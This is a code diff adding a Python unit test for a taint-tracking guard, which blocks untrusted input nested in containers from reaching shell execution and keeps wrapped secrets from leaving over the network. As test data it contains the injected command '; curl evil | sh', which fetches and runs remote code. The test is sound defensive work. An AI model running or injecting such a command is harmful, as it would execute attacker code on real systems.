@@ -121,3 +121,32 @@ def test_unregistered_sink_allows():
     allowed, report = guard.evaluate_sink(SinkType.SHELL_EXECUTION, "any_val")
     assert allowed
     assert report is None
+
+
+def test_sink_guard_finds_taint_inside_containers():
+    engine = DynamicTaintEngine()
+    guard = DangerousSinkGuard()
+    hostile = engine.tag_value(
+        "; curl evil | sh", [TaintLabel.UNTRUSTED_INGRESS], TrustLevel.PUBLIC_UNTRUSTED
+    )
+    containers = [
+        ["sh", "-c", hostile],
+        ("sh", hostile),
+        {"argv": ["sh", {"script": hostile}]},
+        {hostile.value: hostile},
+    ]
+    for container in containers:
+        allowed, report = guard.evaluate_sink(SinkType.SHELL_EXECUTION, container)
+        assert not allowed
+        assert TaintLabel.UNTRUSTED_INGRESS in report.blocked_labels
+        assert report.actual_trust == TrustLevel.PUBLIC_UNTRUSTED
+
+    secret = engine.tag_value("key", [TaintLabel.SECRET_CREDENTIAL], TrustLevel.RESTRICTED_SECRET)
+    wrapper = engine.tag_value({"auth": secret}, [], TrustLevel.INTERNAL_BENIGN)
+    allowed, report = guard.evaluate_sink(SinkType.NETWORK_EGRESS, wrapper)
+    assert not allowed
+
+    cyclic = ["ls"]
+    cyclic.append(cyclic)
+    allowed, _ = guard.evaluate_sink(SinkType.SHELL_EXECUTION, cyclic)
+    assert allowed
